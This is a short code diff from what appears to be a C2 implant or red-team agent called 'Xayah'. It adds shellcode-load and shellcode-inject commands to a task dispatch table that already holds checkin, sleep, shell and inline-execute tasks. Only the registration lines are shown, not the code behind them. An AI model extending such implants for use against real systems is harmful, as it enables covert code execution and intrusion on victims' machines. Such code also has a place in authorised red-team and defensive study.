@@ -271,12 +271,14 @@ XAYAH BOOL XayahInit( VOID )
     XDBG( "XayahInit: all functions resolved" );
 
     /* Task dispatch table */
-    TASK_ADD( XAYAH_CMD_CHECKIN,         SYMBOL( TaskCheckin ) )
-    TASK_ADD( XAYAH_CMD_SLEEP,           SYMBOL( TaskSleep   ) )
-    TASK_ADD( XAYAH_CMD_SHELLEX,         SYMBOL( TaskShellEx ) )
-    TASK_ADD( XAYAH_CMD_SHELL,           SYMBOL( TaskShell   ) )
-    TASK_ADD( XAYAH_CMD_INLINE_EXECUTE,  SYMBOL( TaskInlineExecute ) )
-    TASK_ADD( XAYAH_CMD_EXIT,            SYMBOL( TaskExit    ) )
+    TASK_ADD( XAYAH_CMD_CHECKIN,           SYMBOL( TaskCheckin ) )
+    TASK_ADD( XAYAH_CMD_SLEEP,             SYMBOL( TaskSleep   ) )
+    TASK_ADD( XAYAH_CMD_SHELLEX,           SYMBOL( TaskShellEx ) )
+    TASK_ADD( XAYAH_CMD_SHELL,             SYMBOL( TaskShell   ) )
+    TASK_ADD( XAYAH_CMD_INLINE_EXECUTE,    SYMBOL( TaskInlineExecute ) )
+    TASK_ADD( XAYAH_CMD_SHELLCODE_LOAD,    SYMBOL( TaskShellcodeLoad ) )
+    TASK_ADD( XAYAH_CMD_SHELLCODE_INJECT,  SYMBOL( TaskShellcodeInject ) )
+    TASK_ADD( XAYAH_CMD_EXIT,              SYMBOL( TaskExit    ) )
     TASK_ADD( 0, NULL )
 
     return TRUE;
